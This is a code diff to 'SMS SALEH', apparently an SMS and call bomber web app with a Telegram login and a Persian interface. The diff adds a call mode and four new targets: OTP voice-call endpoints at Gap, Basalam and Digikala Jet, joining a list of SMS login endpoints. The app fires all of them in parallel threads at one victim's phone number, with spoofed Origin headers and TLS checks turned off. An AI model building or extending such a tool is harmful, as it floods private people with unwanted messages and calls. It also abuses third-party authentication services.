@@ -1,6 +1,6 @@
 """
-SMS SALEH - Cyber SMS Sender
-System: Deep Link Telegram Auth + Webhook Bot + Polling
+SMS SALEH - Cyber SMS & Call Sender
+System: Deep Link Telegram Auth + Webhook Bot + Polling + SMS/CALL modes
 """
 
 import os
@@ -55,7 +55,7 @@ TOKEN_TTL = 600
 # ================== سرویس‌ها ==================
 DEFAULT_SERVICES = [
     # ═══════════════════════════════════════════════
-    #    ۲۵ سرویس قبلی (SMS)
+    #    SMS سرویس‌ها
     # ═══════════════════════════════════════════════
     {"name": "Tapsi", "method": "POST", "tags": ["sms", "ride"],
      "url": "https://tap33.me/api/v2/user",
@@ -158,10 +158,6 @@ DEFAULT_SERVICES = [
      "url": "https://api.bale.ai/v1/users/login",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone_number": "{intl}", "send_type": "SMS"}},
-
-    # ═══════════════════════════════════════════════
-    #    ۱۶ سرویس جدید (از تست Pydroid)
-    # ═══════════════════════════════════════════════
     {"name": "AliBaba", "method": "POST", "tags": ["sms", "travel"],
      "url": "https://ws.alibaba.ir/api/v3/account/mobile/otp",
      "headers": {"Content-Type": "application/json", "Accept": "application/json",
@@ -187,11 +183,31 @@ DEFAULT_SERVICES = [
      "headers": {"Content-Type": "application/json", "Accept": "application/json",
                  "Origin": "https://www.namava.ir", "User-Agent": "{ua}"},
      "payload": {"UserName": "{local}"}},
-    {"name": "Gap (Call)", "method": "POST", "tags": ["call", "chat"],
-     "url": "https://core.gap.im/v1/user/add.json",
+
+    # ═══════════════════════════════════════════════
+    #    CALL سرویس‌ها (۴ سرویس)
+    # ═══════════════════════════════════════════════
+    {"name": "Gap (Call)", "method": "GET", "tags": ["call", "chat"],
+     "url": "https://core.gap.im/v1/user/add.json?mobile={intl}&type=IVR",
+     "headers": {"Accept": "application/json", "User-Agent": "{ua}"}},
+
+    {"name": "Basalam (Call)", "method": "POST", "tags": ["call", "market"],
+     "url": "https://auth.basalam.com/otp-request",
      "headers": {"Content-Type": "application/json", "Accept": "application/json",
-                 "User-Agent": "{ua}"},
-     "payload": {"mobile": "{intl}", "type": "IVR"}},
+                 "Origin": "https://basalam.com", "User-Agent": "{ua}"},
+     "payload": {"mobile": "{local}", "client_id": 11, "type": "call"}},
+
+    {"name": "Digikala Jet (Call)", "method": "POST", "tags": ["call", "market"],
+     "url": "https://api.digikalajet.ir/user/login-register/",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://digikalajet.ir", "User-Agent": "{ua}"},
+     "payload": {"phone": "{local}", "otp_call": True}},
+
+    {"name": "Digikala Jet (Call 2)", "method": "POST", "tags": ["call", "market"],
+     "url": "https://api.digikalajet.ir/user/login-register/",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://digikalajet.ir", "User-Agent": "{ua}"},
+     "payload": {"phone": "{local}", "call": True}},
 ]
 
 
@@ -380,7 +396,7 @@ def send_one(svc, ctx):
         url = render(svc["url"], ctx)
         method = svc.get("method", "POST").upper()
         headers = render(svc.get("headers", {}), ctx)
-        kwargs = {"timeout": 6, "headers": headers, "verify": False}
+        kwargs = {"timeout": 8, "headers": headers, "verify": False}
         if "payload" in svc:
             kwargs["json"] = render(svc["payload"], ctx)
         elif "params" in svc:
@@ -472,6 +488,15 @@ HTML_APP = r"""
           padding: 20px; margin-bottom: 16px; box-shadow: 0 0 15px rgba(0,255,65,.1); }
   .label { font-size: 11px; color: var(--muted); margin-bottom: 8px; display: block;
            font-weight: 500; letter-spacing: 2px; font-family: monospace; text-transform: uppercase; }
+  .mode-tabs { display: flex; gap: 8px; }
+  .mode-tab { flex: 1; padding: 12px 6px; background: var(--card2);
+              border: 1px solid var(--border); border-radius: 10px;
+              color: var(--muted); font-size: 12px; font-weight: 700;
+              cursor: pointer; transition: all .2s;
+              font-family: monospace; letter-spacing: 1px; }
+  .mode-tab.active { background: linear-gradient(135deg, var(--green2), var(--green3));
+                     color: #000; border-color: var(--green);
+                     box-shadow: 0 0 15px rgba(0,255,65,.5); }
   input[type="tel"] { width: 100%; padding: 16px 18px; background: var(--card2);
                       border: 1px solid var(--border); border-radius: 12px; color: var(--green);
                       font-size: 18px; outline: none;
@@ -521,7 +546,7 @@ HTML_APP = r"""
     <img src="/logo.png" alt="SMS SALEH" class="logo" onerror="this.style.display='none'">
   </div>
   <h1 class="title">SMS SALEH</h1>
-  <p class="subtitle">CYBER SMS SENDER</p>
+  <p class="subtitle">CYBER SMS &amp; CALL</p>
 
   <div class="total-counter">
     <div class="total-label">Total Messages Sent</div>
@@ -536,7 +561,13 @@ HTML_APP = r"""
   </div>
 
   <div class="card">
-    <span class="label">Phone Number</span>
+    <span class="label">حالت ارسال</span>
+    <div class="mode-tabs">
+      <button class="mode-tab active" data-mode="both" onclick="setMode('both')">SMS + CALL</button>
+      <button class="mode-tab" data-mode="sms" onclick="setMode('sms')">SMS</button>
+      <button class="mode-tab" data-mode="call" onclick="setMode('call')">CALL</button>
+    </div>
+    <span class="label" style="margin-top:14px">Phone Number</span>
     <input type="tel" id="phone" placeholder="09051234567 یا 9051234567"
            maxlength="15" autocomplete="off" inputmode="tel">
     <button class="btn" id="sendBtn" onclick="send()">ارسال</button>
@@ -582,7 +613,15 @@ initMatrix();
 setInterval(drawMatrix, 33);
 window.addEventListener("resize", initMatrix);
 
+let currentMode = "both";
 let totalSent = 0, totalErrors = 0, totalSuccess = 0, rounds = 0;
+
+function setMode(mode) {
+  currentMode = mode;
+  document.querySelectorAll(".mode-tab").forEach(b => {
+    b.classList.toggle("active", b.dataset.mode === mode);
+  });
+}
 
 function setLoading(loading) {
   const btn = $("sendBtn");
@@ -609,7 +648,7 @@ async function send() {
     const res = await fetch("/send", {
       method: "POST",
       headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({phone: raw})
+      body: JSON.stringify({phone: raw, mode: currentMode})
     });
     const data = await res.json();
     if (data.error) {
@@ -712,7 +751,7 @@ HTML_LOGIN = r"""
 <div class="box">
   <img src="/logo.png" alt="SMS SALEH" class="logo" onerror="this.style.display='none'">
   <h1>SMS SALEH</h1>
-  <p class="subtitle">CYBER SMS SENDER</p>
+  <p class="subtitle">CYBER SMS &amp; CALL</p>
 
   <div class="msg">
     🔒 <b>دسترسی محدود</b><br>
@@ -873,9 +912,21 @@ def send():
 
     data = request.get_json(silent=True) or {}
     phone = data.get("phone", "")
+    mode = data.get("mode", "both")
+
     ctx = normalize_phone(phone)
     if not ctx:
         return jsonify({"error": "شماره نامعتبر است"}), 400
+
+    if mode == "sms":
+        targets = [s for s in SERVICES if "sms" in s.get("tags", [])]
+    elif mode == "call":
+        targets = [s for s in SERVICES if "call" in s.get("tags", [])]
+    else:
+        targets = SERVICES
+
+    if not targets:
+        return jsonify({"error": "سرویسی برای این حالت پیدا نشد"}), 400
 
     results = []
     threads = []
@@ -883,7 +934,7 @@ def send():
     def worker(svc):
         results.append(send_one(svc, ctx))
 
-    for svc in SERVICES:
+    for svc in targets:
         t = Thread(target=worker, args=(svc,), daemon=True)
         t.start()
         threads.append(t)
@@ -892,7 +943,7 @@ def send():
         t.join(timeout=12)
 
     results.sort(key=lambda x: (not x["ok"], x["name"]))
-    return jsonify({"results": results})
+    return jsonify({"results": results, "mode": mode})
 
 
 # ================== راه‌اندازی Webhook ==================
